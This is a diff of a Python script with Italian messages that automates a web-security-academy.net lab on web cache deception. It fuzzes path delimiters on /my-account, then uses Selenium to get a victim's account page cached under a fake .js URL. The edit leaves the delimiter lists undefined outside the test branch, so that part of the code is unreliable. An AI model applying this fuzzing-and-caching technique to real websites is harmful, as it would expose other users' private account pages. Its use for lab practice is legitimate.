@@ -194,9 +194,11 @@ def main():
 
     base_url = f"https://{lab_id}.web-security-academy.net"
 
-    working_delimiters = []
 
     if TEST:    # esegue l'intero discovery della vulnerabilità
+        working_paths = []
+        working_delimiters = []
+        
         print_step("INITIAL REQUEST", f"GET {base_url}/")
         response = get_with_cache_retry(
             session,
@@ -262,8 +264,6 @@ def main():
         print_status("Login", response)
         console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
 
-        time.sleep(2)
-
         if response.status_code >= 400:
             print_step("LOGIN ERROR", "Server response body (first 1000 characters):")
             console.print(response.text[:1000], markup=False)
@@ -323,16 +323,17 @@ def main():
 
         delimiters = ['!','"','#','$','%','&',"'",'(',')','*','+',',','-','.',':',';','<','=','>','?','@','[','\\',']','^','_','`','{','|','}','~','%21','%22','%23','%24','%25','%26','%27','%28','%29','%2A','%2B','%2C','%2D',f'%2E',f'%2F','%3A','%3B','%3C','%3D',f'%3E',f'%3F','%40','%5B','%5C','%5D',f'%5E',f'%5F','%60','%7B','%7C','%7D',f'%7E']
         used_delimiters = []
-        while True:
+        for _ in range(0, len(delimiters)):
             def change_delimiter(path_without_segment):
                 '''change the delimiter of the last segment of the path to another one from the list of delimiters'''
                 if len(used_delimiters) == len(delimiters):
-                    print("Tutti i delimitatori sono stati testati, ma nessuno ha funzionato. Esco.")
+                    console.print(" [bold red]Tutti i delimitatori sono stati testati, ma nessuno ha funzionato. Esco.[/bold]")
                     if len(working_delimiters)==0:
-                        print("Nessun delimitatore ha funzionato. Esco.")
+                        console.print(" [bold red]Nessun delimitatore ha funzionato. Esco.[/bold]")
                         sys.exit(1)
+                    return ""
                 new_delimiter = random.choice(delimiters)
-                while new_delimiter == path_without_segment[-1]:
+                while new_delimiter in used_delimiters:
                     new_delimiter = random.choice(delimiters)
 
                 used_delimiters.append(new_delimiter)
@@ -342,8 +343,8 @@ def main():
 
             path_without_extension = change_delimiter(path_without_segment)
             url_without_extension = base_url + path_without_extension
-            print_step("CHANGING NON-EXISTENT SEGMENT - REMOVED '/'", f"GET {url_without_extension}")
-            print(f"  Current path: {path_without_extension}")
+            print_step(F"CHANGING NON-EXISTENT SEGMENT - USING DELIMITER {used_delimiters[-1]}", f"GET {url_without_extension}")
+            console.print(f"  Current path: {path_without_extension}")
 
             response = get_with_cache_retry(
                 session,
@@ -356,18 +357,24 @@ def main():
             time.sleep(2)
 
             if response.status_code == 200:
-                print("trovato un delimiter che funziona!")
-                working_delimiters.append(path_without_extension.split('/')[-1])
-                print(f"  Working delimiters: {working_delimiters}")
-                
+                console.print(" [bold]trovato un delimiter che funziona![/bold]")
+                working_paths.append(path_without_extension.split('/')[-1])
+                working_delimiters.append(used_delimiters[-1])
+                console.print(f"  [bold]Working paths: {working_paths}[/bold]")
+                console.print(f"  [bold]Working delimiters: {working_delimiters}[/bold]")
+
+        console.print(f"\n\n [bold] Discovered working paths: {working_paths}")
+        console.print(f"\n [bold] and working delimiters: {working_delimiters}")
+
     # generate a new uuid for the next request to avoid hitting the cache again
     uuid = str(int(time.time() * 1000))
     random_index = random.randint(0, len(working_delimiters) - 1)
-    caching_path = "/my-account" + ";carlito" + uuid + ".js"
+    console.print(f" \n [bold] We are going to use working delimiter: {working_delimiters[random_index]} and path: {working_paths[random_index]}\n")
+    caching_path = "/my-account" + (working_delimiters[random_index] if TEST else ";") + "carlito" + uuid + ".js"
     page_to_be_cached = base_url + caching_path
     if start_selenium(2, lab_id=lab_id, uuid=uuid, page_to_be_cached=page_to_be_cached, exploit=True)==1:
         if start_selenium(2, lab_id=lab_id, page_to_be_cached=page_to_be_cached, exploit=False)==1:
-            print("Risolto!")
+            console.print(" [bold green]Risolto!")
 
 if __name__ == "__main__":
     sys.exit(main())
